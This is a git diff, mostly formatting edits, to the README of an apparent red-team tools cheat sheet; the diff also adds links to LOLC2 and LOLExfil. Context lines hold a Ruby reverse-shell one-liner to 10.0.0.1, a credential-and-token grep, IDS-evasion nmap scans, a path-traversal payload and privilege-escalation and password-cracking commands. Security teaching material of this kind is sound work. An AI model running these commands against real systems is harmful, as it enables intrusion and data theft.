@@ -6,7 +6,7 @@ Includes: Automation scripts, Reconnaissance tools, Scanning utilities, Exploita
 
 
 
-## 📚 Table of Contents
+## 📚 Table of contents
 
 * [Red team roles](#red-team-roles)
 * [Vulnerability landscape](#vulnerability-landscape)
@@ -17,7 +17,7 @@ Includes: Automation scripts, Reconnaissance tools, Scanning utilities, Exploita
 * [Post-Exploitation](#-post-exploitation)
 * [Web Attacks](#-web-attacks)
 * [Password Attacks](#-password-attacks)
-* [Tools Reference](#-tools-reference)
+* [Tools reference](#-tools-reference)
 * [Explore More](#-explore-more)
 
 
@@ -61,7 +61,7 @@ red-team-tools/
 The vulnerability landscape refers to the evolving environment of cybersecurity threats, including vulnerabilities, attack methods, and exploit vectors targeting organizations, governments, and individuals.
 
 
-#@# Why vulnerabilities exist
+## Why vulnerabilities exist
 
 1. **Human error** – People mess up logic, assumptions, or validation.
 
@@ -96,7 +96,7 @@ The vulnerability landscape refers to the evolving environment of cybersecurity 
 - Hardware tools i.e Flipper zero, Rubber ducky, WiFi pineapple
 
 
-@## Threat landscape
+## Threat landscape
 
 - Email accounts
 - Social media accounts
@@ -104,9 +104,6 @@ The vulnerability landscape refers to the evolving environment of cybersecurity 
 - The organization's technology infrastructure
 - Cloud services
 - People
-
-
-&nbsp;
 
 
 ## 🌟 Tips & tricks
@@ -171,9 +168,6 @@ source ~/.fzf-key-bindings.bash
 ```
 
 
-&nbsp;
-
-
 ### Online privacy & anonymity
 
 Anonymity relies as much on behavior as on tools: one mistake, like logging into a personal account or reusing a username, can completely expose your identity.  
@@ -221,10 +215,6 @@ For example, sending an encrypted message to a friend: they know it's from you, 
 
 
 
-&nbsp;
-
-
-
 ### Automation
 
 ***Automatically install essential hacking & dev tools on a fresh linux install***
@@ -237,8 +227,6 @@ For example, sending an encrypted message to a friend: they know it's from you, 
 - [Encryptz](https://github.com/80h3m14n/encryptz)
 
 
-
-&nbsp;
 
 ### Honeypot checks
 
@@ -272,9 +260,6 @@ ping google.com
 
 
 ⚠️Honeypots intentionally hide or fake everything, and advanced sandboxes will spoof user files, drivers, network, and even synthetic mouse/typing patterns.
-
-
-&nbsp;
 
 
 ### Customization
@@ -328,11 +313,7 @@ A custom shell refers to a user-defined command-line interface for operating sys
 
 
 
-&nbsp;
-
-
-
-## 🔍 Recon & Enumeration
+## 🔍 Recon & enumeration
 
 Reconnaissance (recon) in red teaming is the foundational phase where ethical hackers gather intelligence about a target organization to identify vulnerabilities and plan realistic attack simulations.
 
@@ -386,32 +367,28 @@ grep -Ei 'password|pass|user|login|authorization|bearer|token|cookie|api_key|sec
 
 
 
-&nbsp;
-
-
-
 ## Scanning
 
 The goal of scanning is to discover how the target system responds to various intrusion attempts
 
 
-### Stealth Techniques
+### Stealth techniques
 
 To bypass firewall blocks and avoid IDS/IPS detection:
 
-- Slow Scans: Introduce delays between packets to evade rate-based detection.
+1. Slow Scans: Introduce delays between packets to evade rate-based detection.
 
 ```bash
 sudo nmap -sS -v -v -Pn 192.168.0.0/24
 ```
 
-- Fragmentation: Split packets to confuse firewalls and IDS.
+2. Fragmentation: Split packets to confuse firewalls and IDS.
 
-- Decoy Scans: Use spoofed IPs to hide the real source and overwhelm logging systems.
+3. Decoy Scans: Use spoofed IPs to hide the real source and overwhelm logging systems.
 
-- Custom Source Ports: Bypass firewall rules that allow traffic from specific ports (e.g., DNS on 53)
+4. Custom Source Ports: Bypass firewall rules that allow traffic from specific ports (e.g., DNS on 53)
 
-- Try alternative tools
+5. Try alternative tools
 
 ```bash
 # Nmap full scan
@@ -420,8 +397,7 @@ nmap -p- -T4 -A -v target.com
 sudo nmap 10.0.0.1/24 --open -oG scan-results; cat scan-results | grep "/open" | cut -d " " -f 2
 ```
 
-
-&nbsp;
+This is beneficial in identifying potential vulnerabilities on a target system or network.  
 
 
 ## 💥 Exploitation
@@ -471,6 +447,12 @@ ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i
 ```
 
 
+- [LOLC2](https://lolc2.github.io/)
+- [LOLSaaS](https://lolfsaas.github.io/)
+- [LOLExfil](https://lolexfil.github.io/)
+- [LOLGlobs](https://0xv1n.github.io/LOLGlobs/)
+
+
 
 &nbsp;
 
@@ -480,13 +462,14 @@ ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i
 
 This is where the attacker uses the established access to achieve their goals/intentions.
 
-- Internal recon 
-- Data Exfiltration  
-- Privilege Escalation  
-- Lateral Movement  
-- Command and Control (C2)  
-- Malware installation  
-- Vulnerability exploitation   
+- Internal recon  
+- Post exploitation scanning
+- Vulnerabilities escalation 
+- Lateral movement 
+- Data exfiltration
+- Privilege escalation
+- Payload delivery
+- Command and Control (C2)
 
 
 ```bash
@@ -522,7 +505,6 @@ sudo -l
 find / -writable -type f 2>/dev/null
 ```
 
-&nbsp;
 
 ## 💬 Web Attacks
 
@@ -541,7 +523,6 @@ Web attacks exploit vulnerabilities in applications to steal data, disrupt servi
 ../../../../etc/passwd
 ```
 
-&nbsp;
 
 ## 🔐 Password Attacks
 
@@ -572,8 +553,6 @@ fcrackzip -v -u -D -p rockyou.txt file.zip
 
 ⚠️Strong password hashing algorithms (e.g., scrypt, Argon2) are designed to be memory-hard, reducing the advantage of GPUs and custom hardware by requiring large amounts of memory, thus leveling the playing field
 
-
-&nbsp;
 
 ## 🧰 Tools Reference
 
@@ -618,15 +597,12 @@ Special thanks to individuals whom I incorporated their work into this repo.
 - [Red team tools by A-poc](https://github.com/A-poc/RedTeam-Tools)
 
 
-&nbsp;
-
 
 ## 🧾 License
 
 Free to use, share, and modify under the MIT License.
 
 
-&nbsp;
 
 ## ⚠️ Disclaimer
 
